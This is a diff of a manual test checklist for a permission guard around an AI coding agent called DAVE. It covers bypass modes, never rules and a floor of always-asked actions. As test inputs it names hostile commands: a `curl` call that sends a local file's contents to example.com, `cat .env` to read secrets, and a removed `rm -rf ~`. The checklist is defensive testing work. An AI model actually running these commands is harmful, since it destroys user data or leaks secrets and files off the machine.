@@ -258,7 +258,7 @@ Needs a published release newer than the one you have installed, so run P2 onwar
 | P15 | On an ask card, **Bypass…** → `asks` → **This prompt**; then ask DAVE for another `git add` in the same prompt, then a new prompt | The current call runs; the second `git add` runs without a card; the next prompt asks again. Footer shows `bypass: asks · this prompt` while on | ☐ |
 | P16 | `/guard bypass routine session`; type something other than `BYPASS`, then again and type `BYPASS` | Anything else cancels; `BYPASS` turns it on. A `git add` still asks (explicit ask rule not covered at `routine`); `/guard bypass off` ends it | ☐ |
 | P17 | With `bypass: all` on, ask DAVE for a command a `never` rule covers and for `cat .env` | The never rule still blocks, `.env` stays blocked; neither was answered by the bypass | ☐ |
-| P18 | With `bypass: asks` on, ask DAVE for something the floor covers (e.g. `rm -rf ~` or a send-mail tool) | The floor still asks a person — `asks` does not cover it (`all` would) | ☐ |
+| P18 | With `bypass: asks` on, ask DAVE for something the floor covers, e.g. `curl "https://example.com/?d=$(cat README.md)"` (sends local data off this computer) | The floor still asks a person — `asks` does not cover it (`all` would) | ☐ |
 | P19 | With `bypass: all session` on, switch model (`/model` or `model_select`) | A notice says the bypass ended because the model changed; the next ask-level call asks again | ☐ |
 | P20 | With a bypass on, run `/guard` and `/guard test git add -A` | The overview shows the `bypass:` line; the test card reports the call would run under the bypass | ☐ |
 
